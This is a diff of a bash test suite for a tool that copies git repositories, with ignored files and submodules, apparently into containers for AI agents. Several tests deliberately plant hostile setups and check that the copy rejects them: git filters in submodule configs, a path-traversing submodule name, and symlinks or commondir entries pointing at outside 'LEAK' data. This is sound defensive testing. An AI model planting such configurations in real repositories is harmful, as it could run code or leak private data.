 ln -s "$O" "$TMP/orig/by_link"; WATCH=("$O"); O="$TMP/orig/by_link"; ln -s "$O/a.txt" "$O/ignored/by_link"; ln -s "$O/ignored/not/there" "$O/ignored/dangling"
 ln -s "$TMP_REAL/orig/odd_files/a.txt" "$O/ignored/real"
 make
 stands "odd_files: an original that is named by a link"
-is "odd_files: and links that name it so, or by its real path" "../a.txt ../ignored/not/there ../a.txt" \
-  "$(readlink "$C/ignored/by_link") $(readlink "$C/ignored/dangling") $(readlink "$C/ignored/real")"
+is "odd_files: links that name it so, or by its real path, are not there" "../../../../orig/other ../run/pid ./x/.././../a.txt /usr/bin/env" "$(find "$C" -type l ! -path '*/.git/*' | while IFS= read -r f; do readlink "$f"; done | LC_ALL=C sort | tr '\n' ' ' | sed 's/ $//')"
 
 # One folder can have several spellings, which only the file system can compare.
 spellings() { local p; for p in "$TMP_REAL/ORIG/spelled" "/System/Volumes/Data$TMP_REAL/orig/spelled"; do [[ ! "$p" -ef "$O" ]] || printf '%s\n' "$p"; done; }
@@ -804,9 +1026,8 @@ for f in "${names[@]}"; do ln -s "$f/a.txt" "$O/ignored/$(( i++ ))"; done
 ln -s "$TMP/orig" "$TMP/orig/spelled.parent"; ln -s "$TMP/orig/spelled.parent/spelled/a.txt" "$O/ignored/by_parent"; ln -s "$O/../spelled.not/x" "$O/ignored/not_inside"
 mkdir "$O/ignored/deep"; ln -s "$O/ignored/deep" "$TMP/orig/spelled.deep"; ln -s "$TMP/orig/spelled.deep/x" "$O/ignored/by_deep"; ln -s "$O/ignored/../a.txt" "$O/ignored/back_up"
 make
-want=""; for f in "${!names[@]}"; do want+="../a.txt "; done
-is "spelled: ${#names[@]} spellings, one by a link, and one that only looks like it" "0 $want../a.txt $O/../spelled.not/x ../ignored/deep/x ../a.txt" \
-  "$RC $(for f in "${!names[@]}"; do printf '%s ' "$(readlink "$C/ignored/$f")"; done)$(readlink "$C/ignored/by_parent") $(readlink "$C/ignored/not_inside") $(readlink "$C/ignored/by_deep") $(readlink "$C/ignored/back_up")"
+is "spelled: ${#names[@]} spellings, one by a link, and one that only looks like it, which is there" "0 ignored/not_inside $O/../spelled.not/x" "$RC $(cd "$C" && find ignored -type l) $(readlink "$C/ignored/not_inside")"
+is "spelled: which is said" 1 "$(grep -c "^NOTE: ignored links into the original are not in the copy, nor to a folder above it: .* and $(( ${#names[@]} + 2 )) more$" "$TMP/err")"
 for f in "${names[@]}" "$TMP/orig/spelled.parent/spelled"; do
   "$SCRIPT" "$O" "$f/ignored/copy" >"$TMP/out" 2>"$TMP/err"
   is "dest: one inside the original by another spelling is refused" "1 ERROR:  " "$? $(cut -c1-6 "$TMP/err") $(ls -d "$O/ignored/copy" 2>/dev/null) "
@@ -820,7 +1041,7 @@ is "mixed_modes: a folder with tracked and ignored files has the original's mode
 is "mixed_modes: both files are there" "in555/tracked x" "$(cat "$C/in555/tracked") $(cat "$C/in555/its.env")"
 chmod 755 "$O/in555"
 # Until the copy stands nobody else gets into it. A filter sees it while git writes.
-world closed; g "$O" config filter.up.clean cat; g "$O" config filter.up.smudge "ls -ld . > '$TMP/seen'; cat"; commit_in "$O" .gitattributes '*.up filter=up'; commit_in "$O" b.up small; g "$O" push -q origin main
+world closed; globally filter.up.clean cat; globally filter.up.smudge "ls -ld \"\$(dirname \"\$GIT_DIR\")\" > '$TMP/seen'; cat"; commit_in "$O" .gitattributes '*.up filter=up'; commit_in "$O" b.up small; g "$O" push -q origin main
 printf 'x\n' > "$O/its.env"; chmod 755 "$O"
 make
 is "closed: the copy's folder, while it is made and after" "drwx------ 755" "$(cut -c1-10 "$TMP/seen") $(p_stat_mode "$C")"
@@ -858,7 +1079,7 @@ if (( ${#lets[@]} > 0 )); then
     WAS="$PATH"; PATH="$TMP/onenumber:$PATH"; make; PATH="$WAS"
     is "listed: a list counts, also where another folder has the same number" "0 750 700 750" "$RC $(p_stat_mode "$C/ignored/a") $(p_stat_mode "$C/ignored/b") $(p_stat_mode "$C/ignored/c")"
   fi
-else pass "listed: skipped, no access lists can be made here"; fi
+else skip "listed: no access lists can be made here"; fi
 
 # macOS can lock a file, and cp takes the lock along.
 if command -v chflags >/dev/null 2>&1; then
@@ -869,8 +1090,9 @@ x.env'; g "$O" push -q origin main; g "$O" checkout -qb feat/x; commit_in "$O" .
   make
   stands "locked: files that are locked, one of them not ignored by main"
   rm -rf "${C:?}" 2>/dev/null; [[ ! -e "$C" ]] && pass "locked: the copy can be removed" || fail "locked: the copy cannot be removed: $(find "$C" | head -n 3 | tr '\n' ' ')"
+  rm -rf "${S:?}" 2>/dev/null; [[ ! -e "$S" ]] && pass "locked: and what is for the container" || fail "locked: what is for the container cannot be removed"
   is "locked: the original's are locked as before" "uchg" "$(ls -ldO "$O/ignored/lib/f" | awk '{ print $5 }')"
-else pass "locked: skipped, files cannot be locked so here"; fi
+else skip "locked: files cannot be locked so here"; fi
 
 if [[ "$(id -u)" != 0 ]]; then
   world unreadable; mkdir -p "$O/ignored/db"; printf 'x\n' > "$O/ignored/db/1"; printf 'x\n' > "$O/ignored/key"; printf 'x\n' > "$O/ignored/ok"; chmod 000 "$O/ignored/db" "$O/ignored/key"
@@ -888,31 +1110,62 @@ if [[ "$(id -u)" != 0 ]]; then
   make
   stands "unreadable: one whose name has two lines"
   [[ "$(said)" == WARNING:*two*lines.env* && "$(wc -l < "$TMP/err")" -eq 1 ]] && pass "unreadable: which is said on one line" || fail "unreadable: which is said on one line: $(said)"
-else pass "unreadable: skipped, root may read everything"; fi
+else skip "unreadable: root may read everything"; fi
+
+# Where a tree that a sparse index names is not there, git cannot tell an ignored file from a
+# tracked one, and goes on as if it had asked.
+world tree_not_there; commit_in "$O" in/a; commit_in "$O" out/deep/b; g "$O" push -q origin main; g "$O" checkout -qb mine; commit_in "$O" out/deep/b mine; printf 'x\n' > "$O/1.env"
+g "$O" config remote.origin.promisor true; g "$O" config remote.origin.partialCloneFilter blob:none
+if git -C "$O" sparse-checkout init --cone --sparse-index >/dev/null 2>&1 && g "$O" sparse-checkout set in && LC_ALL=C grep -q sdir "$O/.git/index"; then
+  mkdir -p "$O/out/deep"; printf 'x\n' > "$O/out/deep/2.env"; i="$(git -C "$O" rev-parse HEAD:out)"; [[ -f "$O/.git/objects/${i:0:2}/${i:2}" ]] || fail "tree_not_there: the premise, the tree is an object of its own"; rm -f "$O/.git/objects/${i:0:2}/${i:2}"
+  make
+  is "tree_not_there: no ignored file comes, and that is said" "0  1" "$RC $(cd "$C" && find . -name '*.env') $(grep -c '^WARNING: ignored files are not in the copy, since git cannot tell them from tracked ones here' "$TMP/err")"
+else skip "tree_not_there: this git has no sparse index"; fi
+
+# A folder can hide itself, by a list of its own that names itself too. Those that uv, Python,
+# husky and pytest make do, and in every checkout on this branch they would be new files.
+world hide_themselves; mkdir -p "$O/.venv/bin" "$O/.venv/lib/x" "$O/.husky/_" "$O/py/.cache/v" "$O/half/in" "$O/both" "$O/list/deep"
+printf '*\n' | tee "$O/.venv/.gitignore" "$O/.husky/_/.gitignore" "$O/py/.cache/.gitignore" "$O/both/.gitignore" > /dev/null
+commit_in "$O" .husky/pre-commit; commit_in "$O" both/tracked; g "$O" push -q origin main
+printf 'x\n' | tee "$O/.venv/pyvenv.cfg" "$O/.venv/lib/x/y.py" "$O/.husky/_/husky.sh" "$O/py/.cache/v/z" "$O/both/new" > /dev/null; ln -s /usr/bin/env "$O/.venv/bin/python"; chmod 750 "$O/.venv/bin"
+printf '/in/\n' > "$O/half/.gitignore"; printf 'x\n' > "$O/half/in/f"                    # does not name itself: git status shows it
+printf '/.gitignore\n/deep/.gitignore\n' > "$O/list/.gitignore"; printf '*.o\n' > "$O/list/deep/.gitignore"; printf 'x\n' | tee "$O/list/deep/a.o" "$O/list/deep/a.c" > /dev/null
+make
+stands "hide_themselves"
+is "hide_themselves: they are there, with all that is in them" ".husky/_/.gitignore .husky/_/husky.sh .husky/pre-commit .venv/.gitignore .venv/bin/python .venv/lib/x/y.py .venv/pyvenv.cfg both/tracked list/.gitignore list/deep/.gitignore list/deep/a.o py/.cache/.gitignore py/.cache/v/z 750" \
+  "$(cd "$C" && find .husky .venv both half list py ! -type d 2>/dev/null | LC_ALL=C sort | tr '\n' ' ')$(p_stat_mode "$C/.venv/bin")"
+is "hide_themselves: one that would be new there is not, and that is said" "NOTE: in the copy, though no clone has them, since only a list of their own hides them: .husky/_ and 3 more NOTE: not in the copy, since its branch does not ignore them: both/.gitignore and 2 more " "$(LC_ALL=C sort "$TMP/err" | tr '\n' ' ')"
+g "$O" checkout -qb other; g "$O" rm -q --cached .husky/pre-commit; commit_in "$O" .venv/tracked; g "$O" push -q origin other:main; g "$O" checkout -q --detach; g "$O" fetch -q; g "$O" rm -q --cached .venv/tracked; rm -f "${O:?}/.venv/tracked"
+mkdir "$O/gen"; printf 'gen/*\n' >> "$O/.gitignore"; printf '*.o\n' > "$O/gen/.gitignore"; printf 'x\n' > "$O/gen/a.o"      # ignored, but by a list that does not come
+make
+is "hide_themselves: nor one in which the branch has something, or whose list is ignored by another branch alone" "0 .venv/tracked " "$RC $(cd "$C" && find .venv gen ! -type d 2>/dev/null | tr '\n' ' ')"
 
 # ── Submodules, LFS ──────────────────────────────────────────────────────────
 
 world leaf
 world lib; commit_in "$O" b.txt; g "$O" push -q origin main; g "$O" submodule add -q "$TMP/remote/leaf.git" deep/leaf; g "$O" commit -qm leaf; g "$O" push -q origin main
 LIB="$O"
-world submodule; g "$O" submodule add -q "$TMP/remote/lib.git" 'libs/my lib'; g "$O" commit -qm lib; g "$O" push -q origin main; g "$O" submodule update -q --init --recursive
+world submodule; g "$O" submodule add -q --name my.lib "$TMP/remote/lib.git" 'libs/my lib'; g "$O" commit -qm lib; g "$O" push -q origin main; g "$O" submodule update -q --init --recursive
 SUB="$O/libs/my lib"; printf 'x\n' > "$SUB/its.env"; at="$(git -C "$SUB" rev-parse HEAD)"
 g "$O" config submodule.recurse true
 g "$O" checkout -qb feat/x; g "$SUB" checkout -qb work; commit_in "$SUB" mine.txt; g "$SUB" tag mine; g "$O" commit -qam moved
-modules=('HEAD|.|main' 'HEAD|libs/my lib|-' 'HEAD|libs/my lib/deep/leaf|-')
+modules=('HEAD|.|main' 'HEAD|libs/my lib|-')
 make
-stands "submodule: with one inside it, and work in the original" "${modules[@]}"
+stands "submodule: and work in the original" "${modules[@]}"
+is "submodule: the one inside it is left out, which is said" "1 " "$(grep -c '^WARNING: submodules in submodules are not in the copy\..*They are: "libs/my lib/deep/leaf"$' "$TMP/err") $(ls -A "$C/libs/my lib/deep/leaf")"
+is "submodule: a container gets its settings and hooks, too" "config hooks modules/my.lib/config modules/my.lib/hooks" "$(tr '\n' ' ' < "$S/mounts" | sed 's/ $//')"
+is "submodule: each of them is there, and in the copy as well" "" "$(while IFS= read -r f; do for i in "$S/$f" "$C/.git/$f"; do [[ "$f" == *hooks && -d "$i" && ! -L "$i" ]] || [[ "$f" == *config && -f "$i" && ! -L "$i" ]] || printf '%s ' "$i"; done; done < "$S/mounts")"
 is "submodule: at the commit main names" "$at b.txt" "$(git -C "$C/libs/my lib" rev-parse HEAD) $(cat "$C/libs/my lib/b.txt")"
 is "submodule: a file it ignores" "x" "$(cat "$C/libs/my lib/its.env" 2>&1)"
-is "submodule: its remote" "$TMP/remote/lib.git" "$(git -C "$C/libs/my lib" remote get-url origin)"
-is "submodule: git knows it as one" " $at" "$(c submodule status -- 'libs/my lib' | cut -c1-41)"
+is "submodule: its remote" "$TMP/remote/lib.git" "$(git config --file "$S/modules/my.lib/config" remote.origin.url)"
+is "submodule: git knows it as one, on the host as one that is not set up there" "-$at" "$(c submodule status -- 'libs/my lib' | cut -c1-41)"
 is "submodule: no branch of its own came along" "" "$(git -C "$C/libs/my lib" for-each-ref refs/heads/)"
 is "submodule: what the remote had is on record" "$at" "$(git -C "$C/libs/my lib" rev-parse refs/ai-containers/known/HEAD)"
 mv "${C%/*}" "$TMP/copies/mounted"; C="$TMP/copies/mounted/${O##*/}"
 # Before git submodule update, which would mend a path that no longer holds.
 stands "submodule: at another place, as in the container" "${modules[@]}"
-g "$C/libs/my lib" fetch -q; g "$C" submodule update -q --init --recursive
-stands "submodule: git submodule update has nothing to do" "${modules[@]}"
+mounted; g "$C/libs/my lib" fetch -q; as_said
+is "submodule: what the message says gets the one inside it" "a.txt " "$(cat "$C/libs/my lib/deep/leaf/a.txt") $(c status --porcelain)"
 make --no-ignored
 stands "submodule: --no-ignored" "${modules[@]}"
 no_file "submodule: --no-ignored goes for its files too" 'libs/my lib/its.env'
@@ -931,8 +1184,8 @@ world module_behind; g "$O" submodule add -q "$TMP/remote/lib.git" lib; g "$O" c
 clone "$R" "$TMP/ahead" --recurse-submodules; commit_in "$TMP/ahead/lib" more.txt; g "$TMP/ahead/lib" push -q origin HEAD:refs/heads/more; g "$TMP/ahead" commit -qam more; g "$TMP/ahead" push -q origin main; g "$O" fetch -q --no-recurse-submodules
 make
 stands "submodule: one whose commit is not in the original is left for git submodule update"
-[[ "$(said)" == NOTE:*lib* ]] && pass "submodule: which is said" || fail "submodule: which is said: $(said)"
-g "$C" submodule update -q --init lib; is "submodule: which gets it" "more.txt" "$(cat "$C/lib/more.txt")"
+[[ "$(said)" == NOTE:*': lib ' ]] && pass "submodule: which is said" || fail "submodule: which is said: $(said)"
+mounted; as_said; is "submodule: which gets it" "more.txt" "$(cat "$C/lib/more.txt")"
 
 world module_unused; g "$O" submodule add -q "$TMP/remote/lib.git" lib; g "$O" commit -qm lib; g "$O" push -q origin main; g "$O" submodule deinit -f lib
 make
@@ -943,12 +1196,17 @@ world module_forms; g "$O" submodule add -q "$TMP/remote/lib.git" abs; clone "$T
 [[ -d "$O/old/.git" ]] || fail "submodule: the premise, one with a .git folder of its own"
 git config --file "$O/.git/modules/abs/config" core.worktree "$O/abs"; printf 'gitdir: %s\n' "$O/.git/modules/abs" > "$O/abs/.git"
 make
-stands "submodule: tied by absolute paths, or with its own .git folder and a relative URL" 'HEAD|.|main' 'HEAD|abs|-' 'HEAD|old|-'
+stands "submodule: tied by absolute paths, and one with its own .git folder" 'HEAD|.|main' 'HEAD|abs|-'
+[[ "$(said)" == 'WARNING: submodules are not in the copy whose git directory is not in .git/modules. '*' submodule absorbgitdirs'*'They are: old ' ]] && pass "submodule: the second is left out, and that is said" || fail "submodule: the second is left out, and that is said: $(said)"
+g "$O" submodule absorbgitdirs
+make
+stands "submodule: with a relative URL, and after what it says to run" 'HEAD|.|main' 'HEAD|abs|-' 'HEAD|old|-'
+is "submodule: of which nothing is said" "" "$(said)"
 
 # What an agent can write: a submodule's configuration, and a .git in its checkout.
 world module_filter; git init -q "$TMP/filtered"; commit_in "$TMP/filtered" .gitattributes '*.up filter=up'; commit_in "$TMP/filtered" b.up small; git init -q --bare "$TMP/remote/filtered.git"; g "$TMP/filtered" push -q "$TMP/remote/filtered.git" main
-g "$O" submodule add -q "$TMP/remote/filtered.git" one; clone "$TMP/remote/filtered.git" "$O/two"; g "$O" submodule add -q "$TMP/remote/filtered.git" two; g "$O" commit -qm two; g "$O" push -q origin main
-spied "$O/.git/modules/one/config" module; spied "$O/two/.git/config" planted; rm -f "${TMP:?}/ran"
+for f in one two; do g "$O" submodule add -q "$TMP/remote/filtered.git" "$f"; done; g "$O" commit -qm two; g "$O" push -q origin main
+spied "$O/.git/modules/one/config" module; spied "$O/.git/modules/two/config" planted; rm -f "${TMP:?}/ran"
 make
 unspied "submodule: a filter of its own configuration does not run"
 stands "submodule: with filters of their own" 'HEAD|.|main' 'HEAD|one|-' 'HEAD|two|-'
@@ -958,7 +1216,7 @@ rm -f "${TMP:?}/ran"
 # The original's submodule is a partial clone without the commit that main names now.
 # git would fetch it, and so write into the original.
 world module_partial; git -C "$TMP/remote/lib.git" config uploadpack.allowFilter true; git -C "$TMP/remote/lib.git" config uploadpack.allowAnySHA1InWant true
-clone "file://$TMP/remote/lib.git" "$O/lib" --filter=blob:none; g "$O" submodule add -q "file://$TMP/remote/lib.git" lib; g "$O" commit -qm lib
+clone "file://$TMP/remote/lib.git" "$O/lib" --filter=blob:none; g "$O" submodule add -q "file://$TMP/remote/lib.git" lib; g "$O" submodule absorbgitdirs; g "$O" commit -qm lib
 commit_in "$LIB" newer.txt; g "$LIB" push -q origin main; g "$O" update-index --cacheinfo "160000,$(git -C "$LIB" rev-parse HEAD),lib"; g "$O" commit -qm newer; g "$O" push -q origin main
 make
 stands "submodule: a partial clone is not made to fetch"
@@ -971,6 +1229,7 @@ g "$O" config submodule.../evil.url "$TMP/remote/leaf.git"; commit_in "$O" .gitm
 make
 stands "submodule: a name that leads out of its place is left alone"
 no_file "submodule: and nothing is written there" .git/evil
+is "submodule: which is said" 1 "$(grep -c '^WARNING: submodules are not in the copy whose name is not plain.*: x/y$' "$TMP/err")"
 
 # Where the file system does not tell letters apart, git puts the link x in the place
 # of the folder X, and a submodule in there would be written to where x leads.
@@ -980,12 +1239,16 @@ make
 is "submodule: none is written through a link" "0 " "$RC $(ls -A "$TMP/elsewhere/y")"
 
 # A filter that needs the objects in .git/lfs, as git-lfs's does, but is a script.
+lfs_name() {  # <text, for printf>: where git-lfs has a file with that in it
+  local sum; printf "$1" > "$TMP/lfs.text"; sum="$(sha256sum "$TMP/lfs.text" 2>/dev/null || shasum -a 256 "$TMP/lfs.text")"; sum="${sum%% *}"
+  printf '%s/%s/%s' "${sum:0:2}" "${sum:2:2}" "$sum"
+}
 world lfs; cat > "$TMP/bin/lfs-smudge" <<'SH'
 #!/bin/sh
 read -r oid; exec cat "$(git rev-parse --git-dir)/lfs/objects/$oid"
 SH
-chmod +x "$TMP/bin/lfs-smudge"; mkdir -p "$O/.git/lfs/objects/ab" "$O/.git/lfs/tmp"; printf 'large\ncontent\n' > "$O/.git/lfs/objects/ab/cd"; printf 'x\n' > "$O/.git/lfs/tmp/half"
-globally filter.large.clean 'echo ab/cd'; globally filter.large.smudge "$TMP/bin/lfs-smudge"; globally filter.large.required true
+chmod +x "$TMP/bin/lfs-smudge"; i="$(lfs_name 'large\ncontent\n')"; mkdir -p "$O/.git/lfs/objects/${i%/*}" "$O/.git/lfs/tmp"; printf 'large\ncontent\n' > "$O/.git/lfs/objects/$i"; printf 'x\n' > "$O/.git/lfs/tmp/half"
+globally filter.large.clean "echo $i"; globally filter.large.smudge "$TMP/bin/lfs-smudge"; globally filter.large.required true
 printf 'large\ncontent\n' > "$O/x.bin"; printf '*.bin filter=large -text\n' > "$O/.gitattributes"; g "$O" add .; g "$O" commit -qm large; g "$O" push -q origin main
 make
 stands "lfs: with a filter that takes them from .git/lfs"
@@ -993,11 +1256,11 @@ is "lfs: the objects are there, and what was half done is not" "objects" "$(ls -
 is "lfs: the file is whole" "large content" "$(tr '\n' ' ' < "$C/x.bin" | sed 's/ $//')"
 globally filter.large.smudge false
 make
-refused "lfs: a filter that must work and does not" 1 "" "x.bin"
+refused "lfs: a filter that must work and does not" 5 "" "x.bin"
 
 g "$O" config remote.origin.promisor false
 make
-refused "lfs: the same, and the repository says that it is no partial clone" 1 "" "x.bin"
+refused "lfs: the same, and the repository says that it is no partial clone" 5 "" "x.bin"
 [[ "$(said)" != *'partial clone'* ]] && pass "lfs: which is believed" || fail "lfs: which is believed: $(said)"
 
 if command -v git-lfs >/dev/null 2>&1; then
@@ -1046,7 +1309,9 @@ if command -v git-lfs >/dev/null 2>&1; then
   unspied "lfs_local: which starts none of the programs either"
   g "$O" lfs install --local --skip-smudge --force; make
   is "lfs_local: with --skip-smudge they are pointers, as in the original, and nothing is said" "0 version " "$RC $(cut -d' ' -f1 "$C/1.bin" | head -n 1) $(grep -v 'pointers in the copy' "$TMP/err")"
-else pass "lfs_real: skipped, no git-lfs here"; fi
+else skip "lfs_real: no git-lfs here"; fi
+
+number() { if stat -c '%d %i' / >/dev/null 2>&1; then stat -c '%d %i' "$1"; else stat -f '%d %i' "$1"; fi; }
 
 # ── What a container can plant ───────────────────────────────────────────────
 
@@ -1074,9 +1339,9 @@ swept() {
   for f in "$@"; do grep -q "^WARNING:.*${f%/}" "$TMP/err" || missing+=" $f"; done
   is "$what: each is said" "" "$missing"
 }
-single=(info/exclude info/attributes info/sparse-checkout packed-refs shallow index sharedindex.0 config.worktree refs/tags/one refs/tags/many/
-  refs/remotes/origin/more/ objects/info/commit-graph objects/zz/ lfs/objects/ab/ lfs/objects/cd/one git-crypt/keys/)
-whole=(info/ lfs/ git-crypt/ refs/tags/ hooks/)
+# Of these nothing is wanted that a link leads to; without the others there is no copy.
+spare=(info/exclude info/attributes info/sparse-checkout lfs/objects/ab/ lfs/objects/cd/ef/ git-crypt/keys/)
+needed=(packed-refs shallow index sharedindex.0 config.worktree refs/tags/one refs/tags/many/ refs/remotes/origin/more/ refs/tags/ refs/ objects/ab/ objects/info/ objects/pack/ objects/ config)
 world lib0; clone "$TMP/remote/lib0.git" "$OUTSIDE/fork"; commit_in "$OUTSIDE/fork" private.txt LEAK; private="$(git -C "$OUTSIDE/fork" rev-parse HEAD)"; printf 'LEAK\n' > "$OUTSIDE/fork/its.env"; at="$(git -C "$O" rev-parse HEAD)"
 # swept_world <name>: an original with loose refs and a submodule lib with loose refs.
 swept_world() {
@@ -1087,36 +1352,44 @@ swept_world() {
     git config --file "$gd/config" extensions.worktreeConfig true
   done
 }
-swept_world sweep_single; plant "$O/.git" "${single[@]}"
+swept_world sweep_spare; plant "$O/.git" "${spare[@]}"; plant "$O/.git/modules/lib" "${spare[@]}"
 make
-swept "sweep: single things of .git" "${single[@]}"
+swept "sweep: single things of .git, here and in a submodule"
+stands "sweep: single things of .git, here and in a submodule" 'HEAD|.|main' 'HEAD|lib|-'
 is "sweep: the rest is there" "x a.txt" "$(cat "$C/its.env") $(cat "$C/lib/a.txt")"
-swept_world sweep_whole; plant "$O/.git" "${whole[@]}"
+is "sweep: they are said on one line" "1 1" "$(wc -l < "$TMP/err" | tr -d ' ') $(grep -c "^WARNING: links in the original's git directory are not followed.*\.git/.* and 11 more$" "$TMP/err")"
+swept_world sweep_whole; plant "$O/.git" info/ lfs/ git-crypt/ hooks/; plant "$O/.git/modules/lib" info/ lfs/ git-crypt/ hooks/
 make
-swept "sweep: whole folders of .git" "${whole[@]}"
-stands "sweep: whole folders of .git" 'HEAD|.|main' 'HEAD|lib|-'
-swept_world sweep_module; plant "$O/.git/modules/lib" "${single[@]}"
+swept "sweep: whole folders of .git, here and in a submodule"
+stands "sweep: whole folders of .git, here and in a submodule" 'HEAD|.|main' 'HEAD|lib|-'
+is "sweep: they are said on one line, too" "1 1" "$(wc -l < "$TMP/err" | tr -d ' ') $(grep -c "^WARNING: links in the original's git directory are not followed.*\.git/.* and 7 more$" "$TMP/err")"
+for gd in .git .git/modules/lib; do for f in "${needed[@]}"; do
+  swept_world "sweep_$(( RUNS ))"; plant "$O/$gd" "$f"
+  make
+  refused "sweep: $gd/$f" 5 "" "$gd/${f%/} is a link"
+done; done
+# What has no name of an object's is nobody's loss: git makes the rest of objects/ anew.
+swept_world sweep_no_object; for gd in "$O/.git" "$O/.git/modules/lib"; do plant "$gd" objects/info/commit-graph objects/zz/ objects/pack/pack-1.pack; done
 make
-swept "sweep: single things of a submodule" "${single[@]/#/modules/lib/}"
-swept_world sweep_module_whole; plant "$O/.git/modules/lib" "${whole[@]}"
-make
-swept "sweep: whole folders of a submodule" "${whole[@]/#/modules/lib/}"
-stands "sweep: whole folders of a submodule" 'HEAD|.|main' 'HEAD|lib|-'
+swept "sweep: what is no object, in objects/"
+stands "sweep: what is no object, in objects/" 'HEAD|.|main' 'HEAD|lib|-'
+is "sweep: of which nothing is said" "" "$(said)"
 
 # Without these there is no copy: its settings, its git directory, or where that keeps
 # its refs and objects.
-swept_world sweep_config; cp "$O/.git/config" "$OUTSIDE/config"; git config --file "$OUTSIDE/config" user.name LEAK; rm -f "${O:?}/.git/config"; ln -s "$OUTSIDE/config" "$O/.git/config"
-make
-refused "sweep: .git/config" 1 "" ".git/config"
 world sweep_git; mv "$O/.git" "$OUTSIDE/moved.git"; ln -s "$OUTSIDE/moved.git" "$O/.git"
 make
-refused "sweep: .git itself, as a link" 1 "" "gitdir:"
+refused "sweep: .git itself, as a link" 5 "" "gitdir:"
 rm -f "${O:?}/.git"; mv "$OUTSIDE/moved.git" "$O/.git.d"; ln -s .git.d "$O/.git"; printf '.git.d\n' >> "$O/.git/info/exclude"
 make
 is "sweep: .git as a link that stays in the original" "0 main" "$RC $(c branch --format='%(refname:short)')"
 world sweep_commondir; printf '%s\n' "$OUTSIDE/fork/.git" > "$O/.git/commondir"
 make
-refused "sweep: a commondir in .git" 1 "" "another repository"
+refused "sweep: a commondir in .git" 5 "" "$(p_realdir "$O")/.git/commondir sends git to another repository, $(p_realdir "$OUTSIDE/fork")/.git, "
+[[ "$(said)" == *'remove that one file, and nothing else'* && "$(said)" != *'worktree repair'* && "$(said)" != *"remove $(p_realdir "$O")/.git"* ]] && pass "sweep: what to remove is that file, and not .git with the user's branches" || fail "sweep: what to remove is that file, and not .git with the user's branches: $(said)"
+rm -f "${O:?}/.git/commondir"
+make
+stands "sweep: after that"
 
 # holds <commit>: whether any object folder of the copy has it.
 holds() { local d; while IFS= read -r d; do GIT_OBJECT_DIRECTORY="$d" git -C "$C" cat-file -e "$1" 2>/dev/null && return 0; done < <(find "$C" -type d -name objects); return 1; }
@@ -1128,32 +1401,22 @@ for f in dir file folder; do mv "$O/.git/modules/$f" "$OUTSIDE/$f.was"; done
 rm -f "${O:?}/dir/.git" "${O:?}/file/.git"; ln -s "$OUTSIDE/fork/.git" "$O/dir/.git"; printf 'gitdir: %s\n' "$OUTSIDE/fork/.git" > "$O/file/.git"
 mv "$O/folder" "$OUTSIDE/folder.d"; ln -s "$OUTSIDE/fork" "$O/folder"; WATCH=("$OUTSIDE/fork")
 make
-swept "forks: a submodule that leads to another repository" 'modules/link' 'modules/common/commondir' 'dir/.git' 'file/.git' '/folder'
+swept "forks: a submodule that leads to another repository" 'modules/link' 'git directory is not in .git/modules.*: common and 2 more' '/folder'
 holds "$private" && fail "forks: a commit of that repository's own came along" || pass "forks: nothing of that repository came along"
 is "forks: they are not checked out" "" "$(find "$C"/{link,common,dir,file,folder} -mindepth 1 | head -n 5)"
-
-# Objects that lie outside are handed over by git, those that are wanted alone.
-world objects_out; secret="$(printf 'LEAK\n' | git -C "$O" hash-object -w --stdin)"; mkdir "$OUTSIDE/objects"
-for f in "$O"/.git/objects/[0-9a-f][0-9a-f]; do mv "$f" "$OUTSIDE/objects/"; ln -s "$OUTSIDE/objects/${f##*/}" "$f"; done; WATCH=("$OUTSIDE/objects")
-make
-stands "objects_out: folders of objects that lie outside"
-swept "objects_out: folders of objects that lie outside" 'objects/'
-is "objects_out: the history is there" "" "$(c fsck --full --no-dangling --no-progress)"
-holds "$secret" && fail "objects_out: an object nobody asked for came along" || pass "objects_out: and no other object"
 
 # core.excludesFile is a pointer too.
 world excludes_out; printf 'LEAK\n*.mine\n' > "$OUTSIDE/ignore"; g "$O" config include.path ../mine.conf; git config --file "$O/mine.conf" core.excludesFile "$OUTSIDE/ignore"
 g "$O" submodule add -q "$TMP/remote/lib0.git" lib; g "$O" commit -qm lib; g "$O" push -q origin main; git config --file "$O/.git/modules/lib/config" core.excludesFile "$OUTSIDE/ignore"
 make
 swept "excludes_out: named by an included file, and by a submodule" "core.excludesFile.*$OUTSIDE/ignore"
-is "excludes_out: said of both" "2" "$(grep -c '^WARNING:.*core.excludesFile' "$TMP/err")"
 g "$O" config --unset include.path; git config --file "$O/.git/modules/lib/config" --unset core.excludesFile; ln -s "$OUTSIDE/ignore" "$O/ignore.env"
 g "$O" config core.excludesFile ignore.env
 make
 swept "excludes_out: a file in the original that is a link" 'ignore.env'
 ln -s "$O/ignore.env" "$TMP/home/to.original"; g "$O" config core.excludesFile "$TMP/home/to.original"
 make
-swept "excludes_out: a link of the user's to such a one" 'ignore.env'
+swept "excludes_out: a link of the user's to such a one" 'to.original'
 printf 'LEAK\n*.mine\n' > "$TMP/home/ignore"; printf 'x\n' > "$O/a.mine"
 for f in "$TMP/home/ignore" "$(cd "$O" && f=; d="$PWD"; while [[ ! "$d" -ef "$TMP" ]]; do f+=../; d="${d%/*}"; done; printf '%shome/ignore' "$f")"; do
   g "$O" config core.excludesFile "$f"
@@ -1162,61 +1425,104 @@ for f in "$TMP/home/ignore" "$(cd "$O" && f=; d="$PWD"; while [[ ! "$d" -ef "$TM
   no_file "excludes_out: so what it hides stays out" a.mine
 done
 
-# Links to a folder they lie in, and to each other's: four of them filled the copy
-# without end.
-world circles; mkdir -p "$O"/.git/git-crypt/{a,b}; printf 'key\n' > "$O/.git/git-crypt/a/key"
-ln -s . "$O/.git/git-crypt/self"; ln -s ../b "$O/.git/git-crypt/a/x"; ln -s ../a "$O/.git/git-crypt/b/y"; ln -s ../.. "$O/.git/git-crypt/b/up"; ln -s loop "$O/.git/git-crypt/loop"
-mkdir "$O"/.git/git-crypt/{c,d}; ln -s "$O/.git/git-crypt/d" "$O/.git/git-crypt/c/x"; ln -s "$O/.git/git-crypt/c" "$O/.git/git-crypt/d/y"
+# As many as anybody can make, round in a circle or not, are one line.
+world too_many; mkdir -p "$O/.git/git-crypt/keys"; printf 'key\n' > "$O/.git/git-crypt/keys/key"; ln -s . "$O/.git/git-crypt/keys/self"; ln -s ../.. "$O/.git/git-crypt/keys/up"; for (( i = 0; i < 400; i++ )); do ln -s key "$O/.git/git-crypt/keys/$i"; done
 make
-stands "circles: links that lead round"
